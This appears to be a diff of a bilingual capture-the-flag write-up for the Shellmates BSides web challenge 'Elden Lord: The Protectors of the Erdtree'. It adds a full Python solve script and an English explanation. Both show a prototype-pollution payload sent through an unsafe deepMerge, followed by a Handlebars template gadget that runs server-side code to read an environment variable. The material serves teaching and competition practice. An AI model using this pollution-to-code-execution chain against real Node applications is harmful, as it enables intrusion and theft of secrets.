 <div class="code-block" data-lang="text"><div class="code-head"><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code>firstHalf  = y0u_4r3_th3
 secondHalf = 3ld3n_l0rd_54c21bdf2075
 flag       = shellmates{y0u_4r3_th3_3ld3n_l0rd_54c21bdf2075}</code></pre></div>
 <p>On retrouve bien la phrase en leetspeak : <em>you are the elden lord</em>.</p>
-<p>Le script <code>challenges/web/elden-lord-the-protectors-of-the-erdtree/solve.py</code> automatise tout le parcours (création de compte, <code>POST /omen-gate/raise</code>, pollution, sanctum, pray, assemblage). Testé sur une instance neuve :</p>
+<h2 id="le-script-complet">Le script complet</h2>
+<p>Le script <code>challenges/web/elden-lord-the-protectors-of-the-erdtree/solve.py</code> automatise tout le parcours : création de compte, <code>POST /omen-gate/raise</code>, pollution, sanctum, pray, assemblage. Testé sur une instance neuve, il affiche :</p>
 <div class="code-block" data-lang="text"><div class="code-head"><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code>[*] /omen-gate/raise : 200 True /omen-gate-8cc47820fb57527c921f32ff/
 [*] /morgott/configure (pollution) : 500 (RangeError attendu, la pollution persiste)
 [*] /morgott/sanctum : ... &quot;firstHalf&quot;:&quot;y0u_4r3_th3&quot; ...
 [+] firstHalf  = y0u_4r3_th3
 [+] secondHalf = 3ld3n_l0rd_54c21bdf2075
 [+] FLAG : shellmates{y0u_4r3_th3_3ld3n_l0rd_54c21bdf2075}</code></pre></div>
-<h2 id="resolution-flag">Résolution / flag</h2>
+<div class="code-block" data-lang="python"><div class="code-head"><span class="code-lang">python</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code><span class="ch">#!/usr/bin/env python3</span>
+<span class="sd">&quot;&quot;&quot;Elden Lord: The Protectors of the Erdtree (web, id 115).</span>
+
+<span class="sd">Le déploiement live expose l&#39;app Express par joueur derrière l&#39;« Omen Gate » du</span>
+<span class="sd">proxy : POST /omen-gate/raise crée une instance et renvoie /omen-gate-&lt;ward&gt;/.</span>
+<span class="sd">Le proxy résout &lt;ward&gt; via /api/omen-gate/resolve puis reverse-proxy le reste</span>
+<span class="sd">vers le pod Protectors (routes /morgott, /radagon, etc.).</span>
+
+<span class="sd">Exploit :</span>
+<span class="sd">  1. POST /morgott/configure avec un corps JSON contenant __proto__ pour</span>
+<span class="sd">     polluer Object.prototype via deepMerge() :</span>
+<span class="sd">       - clearance = 5  -&gt; /morgott/sanctum croit que gate.clearance &gt;= 5 et</span>
+<span class="sd">         renvoie la première moitié du flag ;</span>
+<span class="sd">       - allowProtoPropertiesByDefault / allowProtoMethodsByDefault = true,</span>
+<span class="sd">         allowedProtoMethods.constructor = true -&gt;</span>
+<span class="sd">         Handlebars 4.7.8 laisse passer l&#39;accès aux propriétés/méthodes héritées.</span>
+<span class="sd">     (deepMerge récurse ensuite sur Object.prototype.pollué et renvoie 500</span>
+<span class="sd">      RangeError, mais la pollution est déjà en place dans le processus.)</span>
+<span class="sd">  2. GET /morgott/sanctum -&gt; firstHalf.</span>
+<span class="sd">  3. POST /radagon/pray avec le payload Handlebars bien connu qui construit</span>
+<span class="sd">     Function via string.sub.constructor, exécute</span>
+<span class="sd">     `return process.env.RADAGON_FLAG`, et l&#39;affiche -&gt; secondHalf.</span>
+<span class="sd">  4. Flag final = shellmates{firstHalf_secondHalf}, conformément au message du</span>
+<span class="sd">     serveur : &quot;speak thyself whole as shellmates{first_second}&quot;.</span>
+<span class="sd">&quot;&quot;&quot;</span>
+<span class="kn">import</span><span class="w"> </span><span class="nn">json</span>
+<span class="kn">import</span><span class="w"> </span><span class="nn">os</span>
+<span class="kn">import</span><span class="w"> </span><span class="nn">re</span>
+<span class="kn">import</span><span class="w"> </span><span class="nn">secrets</span>
+<span class="kn">import</span><span class="w"> </span><span class="nn">time</span>
+<span class="kn">import</span><span class="w"> </span><span class="nn">urllib3</span>
+<span class="kn">import</span><span class="w"> </span><span class="nn">requests</span>
+
+<span class="n">urllib3</span><span class="o">.</span><span class="n">disable_warnings</span><span class="p">()</span>
+<span class="n">BASE</span> <span class="o">=</span> <span class="n">os</span><span class="o">.</span><span class="n">environ</span><span class="o">.</span><span class="n">get</span><span class="p">(</span><span class="s2">&quot;BASE&quot;</span><span class="p">,</span> <span class="s2">&quot;https://web-elden-lord.challenges.bsides.shellmates.club&quot;</span><span class="p">)</span>
+<span class="n">HERE</span> <span class="o">=</span> <span class="n">os</span><span class="o">.</span><span class="n">path</span><span class="o">.</span><span class="n">dirname</span><span class="p">(</span><span class="n">os</span><span class="o">.</span><span class="n">path</span><span class="o">.</span><span class="n">abspath</span><span class="p">(</span><span class="vm">__file__</span><span class="p">))</span>
+
+<span class="k">def</span><span class="w"> </span><span class="nf">main</span><span class="p">():</span>
+    <span class="n">s</span> <span class="o">=</span> <span class="n">requests</span><span class="o">.</span><span class="n">Session</span><span class="p">()</span>
+    <span class="n">s</span><span class="o">.</span><span class="n">verify</span> <span class="o">=</span> <span class="kc">False</span>
+    <span class="n">s</span><span class="o">.</span><span class="n">headers</span><span class="p">[</span><span class="s2">&quot;Connection&quot;</span><span class="p">]</span> <span class="o">=</span> <span class="s2">&quot;close&quot;</span>
+
+    <span class="n">u</span> <span class="o">=</span> <span class="s2">&quot;herald&quot;</span> <span class="o">+</span> <span class="n">secrets</span><span class="o">.</span><span class="n">token_hex</span><span class="p">(</span><span class="mi">4</span><span class="p">)</span>
+    <span class="n">r</span> <span class="o">=</span> <span class="n">s</span><span class="o">.</span><span class="n">post</span><span class="p">(</span><span class="n">BASE</span> <span class="o">+</span> <span class="s2">&quot;/register&quot;</span><span class="p">,</span> <span class="n">data</span><span class="o">=</span><span class="p">{</span><span class="s2">&quot;username&quot;</span><span class="p">:</span> <span class="n">u</span><span class="p">,</span> <span class="s2">&quot;email&quot;</span><span class="p">:</span> <span class="n">u</span> <span class="o">+</span> <span class="s2">&quot;@x.com&quot;</span><span class="p">,</span> <span class="s2">&quot;password&quot;</span><span class="p">:</span> <span class="s2">&quot;Password123&quot;</span><span class="p">},</span> <span class="n">timeout</span><span class="o">=</span><span class="mi">20</span><span class="p">)</span>
+    <span class="nb">print</span><span class="p">(</span><span class="s2">&quot;[*] Compte créé :&quot;</span><span class="p">,</span> <span class="n">u</span><span class="p">,</span> <span class="n">r</span><span class="o">.</span><span class="n">status_code</span><span class="p">,</span> <span class="n">r</span><span class="o">.</span><span class="n">text</span><span class="p">[:</span><span class="mi">80</span><span class="p">])</span>
+
+    <span class="c1"># --- 1. Omen Gate : instance Protectors par joueur ---</span>
+    <span class="n">gate_path</span> <span class="o">=</span> <span class="kc">None</span>
+    <span class="k">for</span> <span class="n">_</span> <span class="ow">in</span> <span class="nb">range</span><span class="p">(</span><span class="mi">20</span><span class="p">):</span>
+        <span class="n">r</span> <span class="o">=</span> <span class="n">s</span><span class="o">.</span><span class="n">post</span><span class="p">(</span><span class="n">BASE</span> <span class="o">+</span> <span class="s2">&quot;/omen-gate/raise&quot;</span><span class="p">,</span> <span class="n">json</span><span class="o">=</span><span class="p">{},</span> <span class="n">timeout</span><span class="o">=</span><span class="mi">20</span><span class="p">)</span>
+        <span class="n">j</span> <span class="o">=</span> <span class="n">r</span><span class="o">.</span><span class="n">json</span><span class="p">()</span>
+        <span class="n">gate_path</span> <span class="o">=</span> <span class="n">j</span><span class="o">.</span><span class="n">get</span><span class="p">(</span><span class="s2">&quot;path&quot;</span><span class="p">)</span>
+        <span class="nb">print</span><span class="p">(</span><span class="s2">&quot;[*] omen-gate/raise :&quot;</span><span class="p">,</span> <span class="n">r</span><span class="o">.</span><span class="n">status_code</span><span class="p">,</span> <span class="n">j</span><span class="o">.</span><span class="n">get</span><span class="p">(</span><span class="s2">&quot;ready&quot;</span><span class="p">),</span> <span class="n">gate_path</span><span class="p">)</span>
+        <span class="k">if</span> <span class="n">j</span><span class="o">.</span><span class="n">get</span><span class="p">(</span><span class="s2">&quot;ready&quot;</span><span class="p">):</span>
+            <span class="k">break</span>
+        <span class="n">time</span><span class="o">.</span><span class="n">sleep</span><span class="p">(</span><span class="mf">1.5</span><span class="p">)</span>
+    <span class="k">if</span> <span class="ow">not</span> <span class="n">gate_path</span><span class="p">:</span>
+        <span class="k">raise</span> <span class="ne">SystemExit</span><span class="p">(</span><span class="s2">&quot;[-] Omen Gate indisponible&quot;</span><span class="p">)</span>
+    <span class="n">G</span> <span class="o">=</span> <span class="n">BASE</span> <span class="o">+</span> <span class="n">gate_path</span><span class="o">.</span><span class="n">rstrip</span><span class="p">(</span><span class="s2">&quot;/&quot;</span><span class="p">)</span>
+
+    <span class="c1"># --- 2. Prototype pollution via deepMerge ---</span>
+    <span class="n">pollute</span> <span class="o">=</span> <span class="p">{</span>
+        <span class="s2">&quot;__proto__&quot;</span><span class="p">:</span> <span class="p">{</span>
+            <span class="s2">&quot;clearance&quot;</span><span class="p">:</span> <span class="mi">5</span><span class="p">,</span>
+            <span class="s2">&quot;allowProtoPropertiesByDefault&quot;</span><span class="p">:</span> <span class="kc">True</span><span class="p">,</span>
+            <span class="s2">&quot;allowProtoMethodsByDefault&quot;</span><span class="p">:</span> <span class="kc">True</span><span class="p">,</span>
+            <span class="s2">&quot;allowedProtoMethods&quot;</span><span class="p">:</span> <span class="p">{</span>
+                <span class="s2">&quot;constructor&quot;</span><span class="p">:</span> <span class="kc">True</span><span class="p">,</span>
+                <span class="s2">&quot;__defineGetter__&quot;</span><span class="p">:</span> <span class="kc">True</span><span class="p">,</span>
+                <span class="s2">&quot;__defineSetter__&quot;</span><span class="p">:</span> <span class="kc">True</span><span class="p">,</span>
+                <span class="s2">&quot;__lookupGetter__&quot;</span><span class="p">:</span> <span class="kc">True</span><span class="p">,</span>
+            <span class="p">},</span>
+            <span class="s2">&quot;allowedProtoProperties&quot;</span><span class="p">:</span> <span class="p">{</span><span class="s2">&quot;__proto__&quot;</span><span class="p">:</span> <span class="kc">True</span><span class="p">},</span>
+        <span class="p">}</span>
+    <span class="p">}</span>
+    <span class="n">r</span> <span class="o">=</span> <span class="n">s</span><span class="o">.</span><span class="n">post</span><span class="p">(</span><span class="n">G</span> <span class="o">+</span> <span class="s2">&quot;/morgott/configure&quot;</span><span class="p">,</span> <span class="n">json</span><span class="o">=</span><span class="n">pollute</span><span class="p">,</span> <span class="n">timeout</span><span class="o">=</span><span class="mi">20</span><span class="p">)</span>
+    <span class="nb">print</span><span class="p">(</span><span class="s2">&quot;[*] /morgott/configure (pollution) :&quot;</span><span class="p">,</span> <span class="n">r</span><span class="o">.</span><span class="n">status_code</span><span class="p">,</span> <span class="s2">&quot;(500 RangeError attendu, la pollution persiste)&quot;</span><span class="p">)</span>
+
+    <span class="n">r</span> <span class="o">=</span> <span class="n">s</span><span class="o">.</span><span class="n">get</span><span class="p">(</span><span class="n">G</span> <span class="o">+</span> <span class="s2">&quot;/morgott/sanctum&quot;</span><span class="p">,</span> <span class="n">timeout</span><span class="o">=</span><span class="mi">20</span><span class="p">)</span>
+    <span class="nb">print</span><span class="p">(</span><span class="s2">&quot;[*] /morgott/sanctum :&quot;</span><span class="p">,</span> <span class="n">r</span><span class="o">.</span><span class="n">status_code</span><span class="p">,</span> <span class="n">r</span><span class="o">.</span><span class="n">text</span><span class="p">)</span>
+    <span class="n">first</span> <span class="o">=</span> <span class="n">r</span><span class="o">.</span><span class="n">json</span><span class="p">()</span><span class="o">.</span><span class="n">get</span><span class="p">(</span><span class="s2">&quot;firstHalf&quot;</span><span class="p">)</span>
+    <span class="k">if</span> <span class="ow">not</span> <span class="n">first</span> <span class="ow">or</span> <span class="n">first</span> <span class="o">==</span> <span class="s2">&quot;MORGOTT_FLAG_NOT_SET&quot;</span><span class="p">:</span>
+        <span class="k">raise</span> <span class="ne">SystemExit</span><span class="p">(</span><span class="s2">&quot;[-] Première moitié non récupérée&quot;</span><span class="p">)</span>
+
+    <span class="c1"># --- 3. Handlebars RCE via pollution pour lire process.env.RADAGON_FLAG ---</span>
+    <span class="n">prayer</span> <span class="o">=</span> <span class="s1">&#39;&#39;&#39;{{#with &quot;s&quot; as |string|}}</span>
+<span class="s1">  {{#with &quot;e&quot;}}</span>
+<span class="s1">    {{#with split as |conslist|}}</span>
+<span class="s1">      {{this.pop}}</span>
+<span class="s1">      {{this.push (lookup string.sub &quot;constructor&quot;)}}</span>
+<span class="s1">      {{this.pop}}</span>
+<span class="s1">      {{#with string.split as |codelist|}}</span>
+<span class="s1">        {{this.pop}}</span>
+<span class="s1">        {{this.push &quot;return process.env.RADAGON_FLAG&quot;}}</span>
+<span class="s1">        {{this.pop}}</span>
+<span class="s1">        {{#each conslist}}</span>
+<span class="s1">          {{#with (string.sub.apply 0 codelist)}}</span>
+<span class="s1">            {{this}}</span>
+<span class="s1">          {{/with}}</span>
+<span class="s1">        {{/each}}</span>
+<span class="s1">      {{/with}}</span>
+<span class="s1">    {{/with}}</span>
+<span class="s1">  {{/with}}</span>
+<span class="s1">{{/with}}&#39;&#39;&#39;</span>
+    <span class="n">r</span> <span class="o">=</span> <span class="n">s</span><span class="o">.</span><span class="n">post</span><span class="p">(</span><span class="n">G</span> <span class="o">+</span> <span class="s2">&quot;/radagon/pray&quot;</span><span class="p">,</span> <span class="n">json</span><span class="o">=</span><span class="p">{</span><span class="s2">&quot;prayer&quot;</span><span class="p">:</span> <span class="n">prayer</span><span class="p">},</span> <span class="n">timeout</span><span class="o">=</span><span class="mi">20</span><span class="p">)</span>
+    <span class="nb">print</span><span class="p">(</span><span class="s2">&quot;[*] /radagon/pray :&quot;</span><span class="p">,</span> <span class="n">r</span><span class="o">.</span><span class="n">status_code</span><span class="p">,</span> <span class="n">r</span><span class="o">.</span><span class="n">text</span><span class="p">[:</span><span class="mi">600</span><span class="p">])</span>
+    <span class="n">resp</span> <span class="o">=</span> <span class="n">r</span><span class="o">.</span><span class="n">json</span><span class="p">()</span><span class="o">.</span><span class="n">get</span><span class="p">(</span><span class="s2">&quot;response&quot;</span><span class="p">,</span> <span class="s2">&quot;&quot;</span><span class="p">)</span>
+    <span class="c1"># La dernière ligne non vide contient la valeur de RADAGON_FLAG</span>
+    <span class="n">second</span> <span class="o">=</span> <span class="kc">None</span>
+    <span class="k">for</span> <span class="n">line</span> <span class="ow">in</span> <span class="nb">reversed</span><span class="p">(</span><span class="n">resp</span><span class="o">.</span><span class="n">splitlines</span><span class="p">()):</span>
+        <span class="n">tok</span> <span class="o">=</span> <span class="n">line</span><span class="o">.</span><span class="n">strip</span><span class="p">()</span>
+        <span class="k">if</span> <span class="n">tok</span><span class="p">:</span>
+            <span class="n">second</span> <span class="o">=</span> <span class="n">tok</span>
+            <span class="k">break</span>
+    <span class="k">if</span> <span class="ow">not</span> <span class="n">second</span><span class="p">:</span>
+        <span class="n">m</span> <span class="o">=</span> <span class="n">re</span><span class="o">.</span><span class="n">findall</span><span class="p">(</span><span class="sa">r</span><span class="s2">&quot;[A-Za-z0-9_]{6,}&quot;</span><span class="p">,</span> <span class="n">resp</span><span class="p">)</span>
+        <span class="n">second</span> <span class="o">=</span> <span class="n">m</span><span class="p">[</span><span class="o">-</span><span class="mi">1</span><span class="p">]</span> <span class="k">if</span> <span class="n">m</span> <span class="k">else</span> <span class="kc">None</span>
+    <span class="k">if</span> <span class="ow">not</span> <span class="n">second</span><span class="p">:</span>
+        <span class="k">raise</span> <span class="ne">SystemExit</span><span class="p">(</span><span class="s2">&quot;[-] Seconde moitié non récupérée&quot;</span><span class="p">)</span>
+
+    <span class="n">flag</span> <span class="o">=</span> <span class="sa">f</span><span class="s2">&quot;shellmates</span><span class="se">{{</span><span class="si">{</span><span class="n">first</span><span class="si">}</span><span class="s2">_</span><span class="si">{</span><span class="n">second</span><span class="si">}</span><span class="se">}}</span><span class="s2">&quot;</span>
+    <span class="nb">print</span><span class="p">(</span><span class="sa">f</span><span class="s2">&quot;[+] firstHalf  = </span><span class="si">{</span><span class="n">first</span><span class="si">}</span><span class="s2">&quot;</span><span class="p">)</span>
+    <span class="nb">print</span><span class="p">(</span><span class="sa">f</span><span class="s2">&quot;[+] secondHalf = </span><span class="si">{</span><span class="n">second</span><span class="si">}</span><span class="s2">&quot;</span><span class="p">)</span>
+    <span class="nb">print</span><span class="p">(</span><span class="s2">&quot;[+] FLAG :&quot;</span><span class="p">,</span> <span class="n">flag</span><span class="p">)</span>
+    <span class="nb">open</span><span class="p">(</span><span class="n">os</span><span class="o">.</span><span class="n">path</span><span class="o">.</span><span class="n">join</span><span class="p">(</span><span class="n">HERE</span><span class="p">,</span> <span class="s2">&quot;protectors_flag.txt&quot;</span><span class="p">),</span> <span class="s2">&quot;w&quot;</span><span class="p">)</span><span class="o">.</span><span class="n">write</span><span class="p">(</span><span class="n">flag</span> <span class="o">+</span> <span class="s2">&quot;</span><span class="se">\n</span><span class="s2">&quot;</span><span class="p">)</span>
+    <span class="k">return</span> <span class="n">flag</span>
+
+<span class="k">if</span> <span class="vm">__name__</span> <span class="o">==</span> <span class="s2">&quot;__main__&quot;</span><span class="p">:</span>
+    <span class="n">main</span><span class="p">()</span></code></pre></div>
+<h2 id="le-flag">Le flag</h2>
 <div class="code-block" data-lang="text"><div class="code-head"><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code>shellmates{y0u_4r3_th3_3ld3n_l0rd_54c21bdf2075}</code></pre></div>
-<h2 id="pourquoi-ca-marche-lecons-debutant">Pourquoi ça marche / leçons débutant</h2>
+      </div>
+      <div class="article-body" data-lang-body="en" hidden>
+<blockquote>
+<p><em>Two guardians bar the Erdtree: the Omen King, who takes any tribute without question, and the Elden Lord, who speaks only the rites he knows. Poison the one, and the other will speak a rite that was never his. The name is sundered in two halves. Make it whole.</em></p>
+</blockquote>
+<p><strong>File:</strong> <code>dist.zip</code> (full Express server)</p>
+<p>The provided application is a Node/Express server (<code>server.js</code>) with two routers. The first, <strong>Morgott</strong> (<code>/morgott</code>), exposes <code>POST /morgott/configure</code>, which takes a JSON &ldquo;tribute&rdquo; object and recursively merges it into <code>throneConfig</code> through <code>deepMerge()</code>. Its <code>GET /morgott/sanctum</code> checks <code>gate.clearance &gt;= 5</code> and, if true, returns the first half of the flag (<code>MORGOTT_FLAG</code>). The second, <strong>Radagon</strong> (<code>/radagon</code>), exposes <code>POST /radagon/pray</code>, which accepts a <strong>Handlebars</strong> template (<code>Handlebars.compile(prayer)</code>), renders it with a fixed context <code>{name:'Tarnished', era:..., lord:'Radagon'}</code>, and returns the result. Handlebars 4.7.8 blocks access to inherited properties and methods (<code>__proto__</code>, <code>constructor</code>, &hellip;) by default, but that protection is configurable through the runtime options.</p>
+<p>The goal is to &ldquo;<strong>poison</strong>&rdquo; Morgott to obtain the first half, then use that prototype pollution to make Radagon &ldquo;speak a rite that was never his&rdquo;: execute Handlebars code and read the <code>RADAGON_FLAG</code> environment variable (the second half). The final flag is <code>shellmates{firstHalf_secondHalf}</code>, as the server itself says: &ldquo;speak thyself whole as <code>shellmates{first_second}</code>&rdquo;.</p>
+<h2 id="en-deepmerge-lets-__proto__-through"><code>deepMerge</code> lets <code>__proto__</code> through</h2>
+<p>The merge function used by Morgott looks like this:</p>
+<div class="code-block" data-lang="js"><div class="code-head"><span class="code-lang">js</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code><span class="kd">function</span><span class="w"> </span><span class="nx">deepMerge</span><span class="p">(</span><span class="nx">target</span><span class="p">,</span><span class="w"> </span><span class="nx">source</span><span class="p">)</span><span class="w"> </span><span class="p">{</span>
+<span class="w">  </span><span class="k">for</span><span class="w"> </span><span class="p">(</span><span class="kd">const</span><span class="w"> </span><span class="nx">key</span><span class="w"> </span><span class="ow">in</span><span class="w"> </span><span class="nx">source</span><span class="p">)</span><span class="w"> </span><span class="p">{</span>
+<span class="w">    </span><span class="k">if</span><span class="w"> </span><span class="p">(</span><span class="nx">source</span><span class="p">[</span><span class="nx">key</span><span class="p">]</span><span class="w"> </span><span class="o">&amp;&amp;</span><span class="w"> </span><span class="ow">typeof</span><span class="w"> </span><span class="nx">source</span><span class="p">[</span><span class="nx">key</span><span class="p">]</span><span class="w"> </span><span class="o">===</span><span class="w"> </span><span class="s1">&#39;object&#39;</span><span class="w"> </span><span class="o">&amp;&amp;</span><span class="w"> </span><span class="o">!</span><span class="nb">Array</span><span class="p">.</span><span class="nx">isArray</span><span class="p">(</span><span class="nx">source</span><span class="p">[</span><span class="nx">key</span><span class="p">]))</span><span class="w"> </span><span class="p">{</span>
+<span class="w">      </span><span class="k">if</span><span class="w"> </span><span class="p">(</span><span class="o">!</span><span class="nx">target</span><span class="p">[</span><span class="nx">key</span><span class="p">]</span><span class="w"> </span><span class="o">||</span><span class="w"> </span><span class="ow">typeof</span><span class="w"> </span><span class="nx">target</span><span class="p">[</span><span class="nx">key</span><span class="p">]</span><span class="w"> </span><span class="o">!==</span><span class="w"> </span><span class="s1">&#39;object&#39;</span><span class="p">)</span><span class="w"> </span><span class="nx">target</span><span class="p">[</span><span class="nx">key</span><span class="p">]</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="p">{};</span>
+<span class="w">      </span><span class="nx">deepMerge</span><span class="p">(</span><span class="nx">target</span><span class="p">[</span><span class="nx">key</span><span class="p">],</span><span class="w"> </span><span class="nx">source</span><span class="p">[</span><span class="nx">key</span><span class="p">]);</span>
+<span class="w">    </span><span class="p">}</span><span class="w"> </span><span class="k">else</span><span class="w"> </span><span class="p">{</span>
+<span class="w">      </span><span class="nx">target</span><span class="p">[</span><span class="nx">key</span><span class="p">]</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="nx">source</span><span class="p">[</span><span class="nx">key</span><span class="p">];</span>
+<span class="w">    </span><span class="p">}</span>
+<span class="w">  </span><span class="p">}</span>
+<span class="w">  </span><span class="k">return</span><span class="w"> </span><span class="nx">target</span><span class="p">;</span>
+<span class="p">}</span></code></pre></div>
+<p>Nothing filters <code>__proto__</code> or <code>constructor.prototype</code>. With <code>express.json</code>, <code>JSON.parse('{"__proto__": {...}}')</code> creates an own <code>__proto__</code> property (JSON.parse does not trigger the setter), and the <code>for...in</code> loop inside <code>deepMerge</code> walks straight into it. Concretely, <code>target</code> is <code>throneConfig</code>, an ordinary object; <code>target["__proto__"]</code> returns <code>Object.prototype</code>; and then <code>deepMerge(Object.prototype, source["__proto__"])</code> writes enumerable properties directly onto <code>Object.prototype</code>.</p>
+<p>Meanwhile, <code>GET /morgott/sanctum</code> does:</p>
+<div class="code-block" data-lang="js"><div class="code-head"><span class="code-lang">js</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code><span class="kd">const</span><span class="w"> </span><span class="nx">gate</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="p">{};</span>
+<span class="k">if</span><span class="w"> </span><span class="p">(</span><span class="nx">gate</span><span class="p">.</span><span class="nx">clearance</span><span class="w"> </span><span class="o">&gt;=</span><span class="w"> </span><span class="mf">5</span><span class="p">)</span><span class="w"> </span><span class="p">{</span><span class="w"> </span><span class="p">...</span><span class="w"> </span><span class="nx">firstHalf</span><span class="o">:</span><span class="w"> </span><span class="nx">process</span><span class="p">.</span><span class="nx">env</span><span class="p">.</span><span class="nx">MORGOTT_FLAG</span><span class="w"> </span><span class="p">...</span><span class="w"> </span><span class="p">}</span></code></pre></div>
+<p><code>gate</code> is an empty object, but it inherits from <code>Object.prototype</code>. If we polluted <code>Object.prototype.clearance = 5</code>, the condition becomes true and Morgott hands over the first half without any further check.</p>
+<h2 id="en-how-handlebars-can-be-re-enabled">How Handlebars can be re-enabled</h2>
+<p>The Handlebars runtime contains <code>internal/proto-access.js</code>:</p>
+<div class="code-block" data-lang="js"><div class="code-head"><span class="code-lang">js</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code><span class="kd">function</span><span class="w"> </span><span class="nx">createProtoAccessControl</span><span class="p">(</span><span class="nx">runtimeOptions</span><span class="p">)</span><span class="w"> </span><span class="p">{</span>
+<span class="w">  </span><span class="p">...</span>
+<span class="w">  </span><span class="k">return</span><span class="w"> </span><span class="p">{</span>
+<span class="w">    </span><span class="nx">properties</span><span class="o">:</span><span class="w"> </span><span class="p">{</span>
+<span class="w">      </span><span class="nx">whitelist</span><span class="o">:</span><span class="w"> </span><span class="nx">createNewLookupObject</span><span class="p">(</span><span class="nx">defaultPropertyWhiteList</span><span class="p">,</span><span class="w"> </span><span class="nx">runtimeOptions</span><span class="p">.</span><span class="nx">allowedProtoProperties</span><span class="p">),</span>
+<span class="w">      </span><span class="nx">defaultValue</span><span class="o">:</span><span class="w"> </span><span class="nx">runtimeOptions</span><span class="p">.</span><span class="nx">allowProtoPropertiesByDefault</span>
+<span class="w">    </span><span class="p">},</span>
+<span class="w">    </span><span class="nx">methods</span><span class="o">:</span><span class="w"> </span><span class="p">{</span>
+<span class="w">      </span><span class="nx">whitelist</span><span class="o">:</span><span class="w"> </span><span class="nx">createNewLookupObject</span><span class="p">(</span><span class="nx">defaultMethodWhiteList</span><span class="p">,</span><span class="w"> </span><span class="nx">runtimeOptions</span><span class="p">.</span><span class="nx">allowedProtoMethods</span><span class="p">),</span>
+<span class="w">      </span><span class="nx">defaultValue</span><span class="o">:</span><span class="w"> </span><span class="nx">runtimeOptions</span><span class="p">.</span><span class="nx">allowProtoMethodsByDefault</span>
+<span class="w">    </span><span class="p">}</span>
+<span class="w">  </span><span class="p">};</span>
+<span class="p">}</span></code></pre></div>
+<p>When <code>template(context)</code> is called without a second argument, <code>options</code> is <code>{}</code> and inherits from <code>Object.prototype</code>. If we polluted <code>Object.prototype</code> with:</p>
+<div class="code-block" data-lang="js"><div class="code-head"><span class="code-lang">js</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code><span class="nx">allowProtoPropertiesByDefault</span><span class="o">:</span><span class="w"> </span><span class="kc">true</span><span class="p">,</span>
+<span class="nx">allowProtoMethodsByDefault</span><span class="o">:</span><span class="w"> </span><span class="kc">true</span><span class="p">,</span>
+<span class="nx">allowedProtoMethods</span><span class="o">:</span><span class="w"> </span><span class="p">{</span><span class="w"> </span><span class="kr">constructor</span><span class="o">:</span><span class="w"> </span><span class="kc">true</span><span class="p">,</span><span class="w"> </span><span class="p">...</span><span class="w"> </span><span class="p">},</span>
+<span class="nx">allowedProtoProperties</span><span class="o">:</span><span class="w"> </span><span class="p">{</span><span class="w"> </span><span class="nx">__proto__</span><span class="o">:</span><span class="w"> </span><span class="kc">true</span><span class="w"> </span><span class="p">}</span></code></pre></div>
+<p>then <code>runtimeOptions.allowProtoPropertiesByDefault</code> and <code>allowProtoMethodsByDefault</code> evaluate to <code>true</code>, and <code>allowedProtoMethods.constructor</code> explicitly re-allows <code>constructor</code> (which <code>defaultMethodWhiteList</code> denies by default). The prototype-access protection collapses, reopening the classic Handlebars gadget.</p>
+<h2 id="en-the-pollution-json">The pollution JSON</h2>
+<p>Here is the body we send:</p>
+<div class="code-block" data-lang="json"><div class="code-head"><span class="code-lang">json</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code><span class="p">{</span>
+<span class="w">  </span><span class="nt">&quot;__proto__&quot;</span><span class="p">:</span><span class="w"> </span><span class="p">{</span>
+<span class="w">    </span><span class="nt">&quot;clearance&quot;</span><span class="p">:</span><span class="w"> </span><span class="mi">5</span><span class="p">,</span>
+<span class="w">    </span><span class="nt">&quot;allowProtoPropertiesByDefault&quot;</span><span class="p">:</span><span class="w"> </span><span class="kc">true</span><span class="p">,</span>
+<span class="w">    </span><span class="nt">&quot;allowProtoMethodsByDefault&quot;</span><span class="p">:</span><span class="w"> </span><span class="kc">true</span><span class="p">,</span>
+<span class="w">    </span><span class="nt">&quot;allowedProtoMethods&quot;</span><span class="p">:</span><span class="w"> </span><span class="p">{</span>
+<span class="w">      </span><span class="nt">&quot;constructor&quot;</span><span class="p">:</span><span class="w"> </span><span class="kc">true</span><span class="p">,</span>
+<span class="w">      </span><span class="nt">&quot;__defineGetter__&quot;</span><span class="p">:</span><span class="w"> </span><span class="kc">true</span><span class="p">,</span>
+<span class="w">      </span><span class="nt">&quot;__defineSetter__&quot;</span><span class="p">:</span><span class="w"> </span><span class="kc">true</span><span class="p">,</span>
+<span class="w">      </span><span class="nt">&quot;__lookupGetter__&quot;</span><span class="p">:</span><span class="w"> </span><span class="kc">true</span>
+<span class="w">    </span><span class="p">},</span>
+<span class="w">    </span><span class="nt">&quot;allowedProtoProperties&quot;</span><span class="p">:</span><span class="w"> </span><span class="p">{</span><span class="w"> </span><span class="nt">&quot;__proto__&quot;</span><span class="p">:</span><span class="w"> </span><span class="kc">true</span><span class="w"> </span><span class="p">}</span>
+<span class="w">  </span><span class="p">}</span>
+<span class="p">}</span></code></pre></div>
+<p>Fun detail: <code>deepMerge</code> then iterates over the inherited properties of the <code>source</code> object (because <code>Object.prototype</code> has just been polluted) and, for object-valued properties (<code>allowedProtoMethods</code>, etc.), ends up merging an object with itself through its inherited property, triggering a <code>RangeError: Maximum call stack size exceeded</code> and a <strong>500</strong> response. It does not matter: the <code>Object.prototype</code> pollution already happened inside the Express process before the error, and it persists across subsequent requests for as long as the instance is alive.</p>
+<h2 id="en-the-omen-gate-in-the-real-deployment">The Omen Gate in the real deployment</h2>
+<p>In the live deployment, the Protectors app is not served directly at the root: each player gets their own instance behind a secret prefix handled by the <code>EldenPortalProxy</code> proxy. The proxy&rsquo;s code lives in <code>/srv/proxy_source.zip</code> on the Messmer pod (readable thanks to Messmer&rsquo;s SSTI) and shows that:</p>
 <ul>
